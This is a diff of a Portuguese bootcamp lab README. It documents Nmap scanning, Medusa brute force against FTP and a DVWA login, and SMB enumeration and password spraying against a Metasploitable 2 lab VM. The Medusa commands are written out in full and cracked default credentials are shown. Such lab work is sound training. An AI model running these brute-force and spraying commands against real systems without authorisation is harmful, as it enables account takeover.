@@ -13,13 +13,13 @@ Projeto prático desenvolvido para o desafio da DIO (Bootcamp Santander Ciberseg
 - **Ferramentas utilizadas:** `Medusa`, `Nmap`, `Enum4linux`, `FTP`, `smbclient` e `DVWA`.
 
 ### Identificação do alvo e varredura de serviços
-![IP do Metasploitable 2](images/01-ip-metasploitable2.jpg)
+![IP do Metasploitable 2](imagens/01-ip-metasploitable2.jpg)
 
 Varredura com Nmap nas portas `21` (FTP), `80` (HTTP/DVWA), `139` e `445` (SMB):
 ```bash
 nmap -sV -p 21,80,139,445 192.168.56.102
 ```
-![Varredura Nmap](images/04-nmap-servicos.jpg)
+![Varredura Nmap](imagens/04-nmap-servicos.jpg)
 
 ---
 
@@ -27,8 +27,8 @@ nmap -sV -p 21,80,139,445 192.168.56.102
 
 Foram criadas listas simples de usuários e senhas para validação dos ataques em laboratório (`wordlists/users.txt` e `wordlists/passwords.txt`).
 
-![Criação das Wordlists](images/02-criacao-wordlists.jpg)
-![Conteúdo das Wordlists](images/03-conteudo-wordlists.jpg)
+![Criação das Wordlists](imagens/02-criacao-wordlists.jpg)
+![Conteúdo das Wordlists](imagens/03-conteudo-wordlists.jpg)
 
 ---
 
@@ -41,28 +41,33 @@ medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M ft
 ```
 O Medusa identificou credenciais válidas (`msfadmin:msfadmin` e `service:service`):
 
-![Medusa FTP msfadmin](images/05-medusa-ftp-msfadmin.jpg)
-![Medusa FTP service](images/06-medusa-ftp-service.jpg)
+![Medusa FTP msfadmin](imagens/05-medusa-ftp-msfadmin.jpg)
+![Medusa FTP service](imagens/06-medusa-ftp-service.jpg)
 
 Validação de acesso via cliente FTP:
 ```bash
 ftp 192.168.56.102
 ```
-![Validação FTP](images/07-validacao-ftp.jpg)
+![Validação FTP](imagens/07-validacao-ftp.jpg)
 
 ---
 
 ### Cenário 2: Automação em Formulário Web (DVWA)
-Com o DVWA configurado no nível de segurança **Low** e utilizando o cookie `PHPSESSID` da sessão autenticada, foi executado o módulo `web-form` do Medusa contra `http://192.168.56.102/dvwa/vulnerabilities/brute/`:
+Sem realizar alterações nas configurações do DVWA no navegador (mantido no estado padrão, com `Security Level: high`), foi executado o Medusa com o módulo `http` apontando para `/dvwa/login.php`:
 
 ```bash
-medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form \
-  -m FORM:"/dvwa/vulnerabilities/brute/?username=USER&password=PASS&Login=Login" \
-  -m FORM_DATA:"get" \
-  -m DENY-SIGNAL:"Username and/or password incorrect" \
-  -m CUSTOM-HEADER:"Cookie: PHPSESSID=<SEU_PHPSESSID>; security=low"
+medusa -h 192.168.56.102 \
+  -U wordlists/users.txt \
+  -P wordlists/passwords.txt \
+  -M http \
+  -m PAGE:'/dvwa/login.php' \
+  -m FORM:'username=USER&password=PASS&Login=Login' \
+  -m FAIL:'Login failed' -t 4
 ```
-![Medusa DVWA](images/08-medusa-dvwa.jpg)
+
+Durante a execução, o módulo `http` exibiu avisos de método inválido (`WARNING: Invalid method` para `PAGE`, `FORM` e `FAIL`) e retornou `ACCOUNT FOUND ... [SUCCESS]` para diversas combinações das wordlists (como `admin`, `user`, `msfadmin`, `service`, `postgres` e `teste`), pois o endpoint `/dvwa/login.php` responde com HTTP 200 sem autenticação HTTP Basic, caracterizando falsos positivos na detecção do módulo `http`. Em seguida, o acesso ao painel do DVWA (`http://192.168.56.102/dvwa/index.php`) foi conferido no navegador.
+
+![Medusa DVWA](imagens/08-medusa-dvwa.jpg)
 
 ---
 
@@ -71,19 +76,21 @@ Primeiro, foi realizada a enumeração de usuários via SMB com `enum4linux`:
 ```bash
 enum4linux -U 192.168.56.102
 ```
-![Enumeração SMB](images/09-enum4linux-smb.jpg)
+![Enumeração SMB](imagens/09-enum4linux-smb.jpg)
 
 Com a lista de usuários salvos em `wordlists/smb_users.txt`, foi executado o *password spraying* testando uma única senha comum (`-p msfadmin`) contra todos os usuários:
 ```bash
 medusa -h 192.168.56.102 -U wordlists/smb_users.txt -p msfadmin -M smbnt -t 4
 ```
-![SMB Wordlist e Spraying](images/10-smb-wordlist-e-spraying.jpg)
+![SMB Wordlist e Spraying](imagens/10-smb-wordlist-e-spraying.jpg)
+![Conta encontrada SMB 1](imagens/11-account-found-smb.jpg)
+![Conta encontrada SMB 2](imagens/12-account-found-smb-2.jpg)
 
 Validação listando os compartilhamentos SMB:
 ```bash
 smbclient -L //192.168.56.102 -U msfadmin
 ```
-![Validação SMB](images/11-validacao-smb.jpg)
+![Validação SMB](imagens/13-validacao-smb.jpg)
 
 ---
 
